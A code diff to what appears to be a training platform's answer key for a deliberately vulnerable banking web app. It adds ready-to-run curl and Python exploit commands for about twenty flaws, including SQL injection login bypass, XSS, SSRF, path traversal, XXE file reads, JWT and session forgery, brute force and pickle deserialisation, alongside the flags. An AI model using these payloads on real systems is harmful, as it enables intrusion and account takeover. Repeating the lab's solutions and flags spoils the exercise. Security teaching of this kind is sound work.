@@ -606,86 +606,108 @@ OBJECTIVES_BY_SLUG = {obj["slug"]: obj for obj in OBJECTIVES}
 
 INSTRUCTOR_SOLUTIONS = {
     "sql_injection": {
+        "command": "curl -i -c cookies.txt -X POST http://127.0.0.1:5000/login \\\n  -d \"username=admin' --&password=anything\"",
         "walkthrough": "On POST /login, enter username `admin' --` with any password. The query becomes `SELECT * FROM users WHERE username='admin' --' AND password_hash='...'`, returning the admin row. Because `row['password_hash'] != md5(pwd)`, the server sets cookie `x_audit_note=FLAG{r0ck_sqli_auth_bypass_91a}` on the 302 redirect.",
         "flag": FLAGS["sql_injection"],
     },
     "idor": {
+        "command": "curl -s -c c.txt -b c.txt -X POST http://127.0.0.1:5000/login -d \"username=arjun.mehta&password=Password@123\" > /dev/null\ncurl -s -b c.txt http://127.0.0.1:5000/accounts/3 | grep -o \"FLAG{[^}]*}\"",
         "walkthrough": "Log in as `arjun.mehta` (account id 2) and request `GET /accounts/3` (Neha Kapoor) or `GET /accounts/1` (Admin). No `user_id` ownership check exists, so the page renders the other customer's transactions and prints `FLAG{r0ck_idor_account_view_2b4}`.",
         "flag": FLAGS["idor"],
     },
     "broken_access_control": {
+        "command": "curl -s http://127.0.0.1:5000/admin/audit-log",
         "walkthrough": "Request `GET /admin/audit-log` without signing in (or as a customer). Unlike `/admin`, this route lacks role verification and dumps all usernames, MD5 hashes, roles, and `FLAG{r0ck_missing_authz_check_7c1}`.",
         "flag": FLAGS["broken_access_control"],
     },
     "privilege_escalation": {
+        "command": "curl -s -X POST http://127.0.0.1:5000/onboard/a91f7e2c \\\n  -d \"username=newadmin&password=Pass@1234&role=admin\"",
         "walkthrough": "Visit `/onboard/a91f7e2c` and submit `POST /onboard/a91f7e2c` with form parameter `role=admin` instead of the hidden `role=support`. The new account is created with `role='admin'` and displays `FLAG{r0ck_onboard_role_trust_d93}`.",
         "flag": FLAGS["privilege_escalation"],
     },
     "stored_xss": {
+        "command": "curl -s -c u.txt -X POST http://127.0.0.1:5000/login -d \"username=arjun.mehta&password=Password@123\"\ncurl -s -b u.txt -X POST http://127.0.0.1:5000/support -d \"subject=Help&body=<script>alert(1)</script>\"\ncurl -s -c a.txt -X POST http://127.0.0.1:5000/login -d \"username=admin&password=Adm1n@2024\"\ncurl -s -b a.txt http://127.0.0.1:5000/admin | grep -o \"FLAG{[^}]*}\"",
         "walkthrough": "As a customer, submit a ticket on `POST /support` with body `<script>alert(1)</script>`. When an admin views `GET /admin`, the ticket renders unescaped via `|safe` and the server detects `<script` and prints `FLAG{r0ck_stored_xss_ticket_55e}`.",
         "flag": FLAGS["stored_xss"],
     },
     "reflected_xss": {
+        "command": "curl -s -b u.txt \"http://127.0.0.1:5000/transactions?q=%3Cscript%3Ealert(1)%3C/script%3E\"",
         "walkthrough": "While logged in, request `GET /transactions?q=<script>alert(1)</script>`. The server wraps `q` in `Markup()` rendered via `|safe` and embeds `<!-- FLAG{r0ck_reflected_xss_search_f12} -->` in the HTML.",
         "flag": FLAGS["reflected_xss"],
     },
     "csrf": {
+        "command": "curl -s -b u.txt -X POST http://127.0.0.1:5000/transfers \\\n  -d \"to_account_number=XXXX-XXXX-7788&amount=5\"",
         "walkthrough": "While authenticated, send `POST /transfers` (`to_account_number=XXXX-XXXX-7788`, `amount=5`) without a same-origin `Referer` header (e.g., via an external auto-submitting HTML form or curl without Referer). No CSRF token is validated, the transfer succeeds, and `FLAG{r0ck_csrf_transfer_no_token_6a8}` is shown.",
         "flag": FLAGS["csrf"],
     },
     "ssrf": {
+        "command": "curl -s -b u.txt -X POST http://127.0.0.1:5000/loans \\\n  -d \"bureau_url=http://127.0.0.1:5000/internal/credit-feed\"",
         "walkthrough": "While logged in, submit `POST /loans` with `bureau_url=http://127.0.0.1:5000/internal/credit-feed`. The server fetches the internal feed via `requests.get()` and returns `FLAG{r0ck_ssrf_credit_bureau_3d7}`.",
         "flag": FLAGS["ssrf"],
     },
     "path_traversal": {
+        "command": "curl -s -b u.txt \"http://127.0.0.1:5000/statements/download?file=../secrets_store/statement_archive.txt\"",
         "walkthrough": "While logged in, request `GET /statements/download?file=../secrets_store/statement_archive.txt`. Lack of containment reads outside `statements/` and returns `FLAG{r0ck_path_traversal_statement_c40}`.",
         "flag": FLAGS["path_traversal"],
     },
     "weak_auth": {
+        "command": "curl -s http://127.0.0.1:5000/robots.txt\ncurl -s http://127.0.0.1:5000/legacy/users-export",
         "walkthrough": "Fetch `GET /robots.txt` to discover `Disallow: /legacy`, then request `GET /legacy/users-export`. The CSV exposes unsalted MD5 hashes (e.g. `Password@123`, `Password@456`, `Adm1n@2024`) and `# FLAG{r0ck_unsalted_md5_hashes_9e2}`.",
         "flag": FLAGS["weak_auth"],
     },
     "session_mgmt": {
+        "command": "curl -s -b \"session=YWRtaW46YWRtaW4=\" http://127.0.0.1:5000/admin | grep -o \"FLAG{[^}]*}\"",
         "walkthrough": "Base64-encode `admin:admin` (`YWRtaW46YWRtaW4=`), set it as cookie `session`, and request `GET /admin`. Because `cookie_val` is absent from `valid_sessions`, `/admin` loads and displays `Session audit: FLAG{r0ck_forgeable_session_b61}`.",
         "flag": FLAGS["session_mgmt"],
     },
     "jwt_weakness": {
+        "command": "python -c \"import jwt, requests; tok=jwt.encode({'sub':'admin','role':'admin'}, 'rb_m0bile_2024', algorithm='HS256'); print(requests.get('http://127.0.0.1:5000/api/mobile/me', headers={'Authorization':'Bearer '+tok}).text)\"",
         "walkthrough": "Call `POST /api/mobile/token` to inspect the JWT structure, then send `GET /api/mobile/me` with either: (a) a forged `alg: none` JWT claiming `role: admin` and empty signature, or (b) an `HS256` token re-signed with weak secret `rb_m0bile_2024` and `role: admin`. The JSON response includes `vault: FLAG{r0ck_jwt_weak_secret_alg_none_1f8}`.",
         "flag": FLAGS["jwt_weakness"],
     },
     "mass_assignment": {
+        "command": "curl -s -c m.txt -b m.txt -X POST http://127.0.0.1:5000/profile \\\n  -d \"display_name=Arjun&bio=hi&is_premium=1&daily_limit=999999\"\ncurl -s -b m.txt http://127.0.0.1:5000/profile | grep -o \"FLAG{[^}]*}\"",
         "walkthrough": "Register via `POST /register` (or update via `POST /profile`) with `is_premium=1` (and optionally `daily_limit=999999`), then visit `GET /profile` to see `FLAG{r0ck_mass_assign_premium_77d}`.",
         "flag": FLAGS["mass_assignment"],
     },
     "insecure_upload": {
+        "command": "curl -s -b u.txt -F \"proof=@sample.txt;filename=../escaped.txt\" http://127.0.0.1:5000/cards",
         "walkthrough": "Send a multipart `POST /cards` upload with `proof` filename `../escaped.txt` (escaping `UPLOAD_DIR`). `os.path.commonpath` detects the escape and renders `FLAG{r0ck_upload_traversal_dispute_a05}`.",
         "flag": FLAGS["insecure_upload"],
     },
     "race_condition": {
+        "command": "curl -s -b neha.txt -X POST http://127.0.0.1:5000/redeem-cashback & \\\ncurl -s -b neha.txt -X POST http://127.0.0.1:5000/redeem-cashback & wait",
         "walkthrough": "As an unredeemed user (e.g., `neha.kapoor`), fire two synchronized concurrent `POST /redeem-cashback` requests within the 0.4s sleep window. Both pass the check, credit ₹100 twice, and set `x_audit_note=FLAG{r0ck_race_cashback_double_9b3}`.",
         "flag": FLAGS["race_condition"],
     },
     "rate_limiting": {
+        "command": "for i in $(seq 1 11); do curl -s -X POST http://127.0.0.1:5000/login -d \"username=arjun.mehta&password=wrong$i\"; done | grep -o \"FLAG{[^}]*}\"",
         "walkthrough": "Submit 10+ consecutive failed `POST /login` attempts for the same username within 60 seconds. The endpoint never throttles and appends `FLAG{r0ck_no_throttle_brute_force_e61}` to the error message.",
         "flag": FLAGS["rate_limiting"],
     },
     "open_redirect": {
+        "command": "curl -i -X POST \"http://127.0.0.1:5000/login?next=https://evil.example.com\" \\\n  -d \"username=arjun.mehta&password=Password@123\"",
         "walkthrough": "Submit valid credentials to `POST /login?next=https://evil.example.com` without following redirects. The 302 response sets `Location: https://evil.example.com` and `X-Redirect-Audit: FLAG{r0ck_open_redirect_next_param_44c}`.",
         "flag": FLAGS["open_redirect"],
     },
     "xxe": {
+        "command": "curl -s -b u.txt -X POST http://127.0.0.1:5000/statements/import \\\n  --data-urlencode \"xml=<!DOCTYPE foo [<!ENTITY xxe SYSTEM 'file:///secrets_store/xxe_only.txt'>]><foo>&xxe;</foo>\"",
         "walkthrough": "Submit `POST /statements/import` with `xml=<!DOCTYPE foo [<!ENTITY xxe SYSTEM \"file://<bank_dir>/secrets_store/xxe_only.txt\">]><foo>&xxe;</foo>` (or relative `secrets_store/xxe_only.txt`). `lxml` resolves the file and outputs `FLAG{r0ck_xxe_statement_import_7aa}`.",
         "flag": FLAGS["xxe"],
     },
     "insecure_deserialization": {
-        "walkthrough": "Craft a safe Python pickle payload whose `__reduce__` returns a non-dict object such as `(str, ('pwned',))`, Base64-encode it into cookie `notif_prefs`, and request `GET /notifications`. The page unpickles it and displays `FLAG{r0ck_pickle_notif_prefs_rce_2d9}`.",
+        "command": "python -c \"import pickle, base64, requests; p=base64.b64encode(pickle.dumps('pwned')).decode(); print(requests.get('http://127.0.0.1:5000/notifications', cookies={'notif_prefs':p}).text)\"",
+        "walkthrough": "Craft a safe Python pickle payload whose `__reduce__` returns a non-dict object (or non-dict pickled string/tuple), Base64-encode it into cookie `notif_prefs`, and request `GET /notifications`. The page unpickles it and displays `FLAG{r0ck_pickle_notif_prefs_rce_2d9}`.",
         "flag": FLAGS["insecure_deserialization"],
     },
     "business_logic_info_exposure": {
+        "command": "curl -s -b u.txt -X POST http://127.0.0.1:5000/transfers \\\n  -d \"to_account_number=XXXX-XXXX-7788&amount=-50\"",
         "walkthrough": "Either submit `POST /transfers` with `to_account_number=XXXX-XXXX-7788` and `amount=-50` (crediting sender and debiting recipient), or visit `GET /legacy/users-export`. Both return `FLAG{r0ck_negative_transfer_and_backup_leak_5f0}`.",
         "flag": FLAGS["business_logic_info_exposure"],
     },
 }
+
+LAB_SOLUTIONS = INSTRUCTOR_SOLUTIONS
 
 
 CAREER_PATHS = [
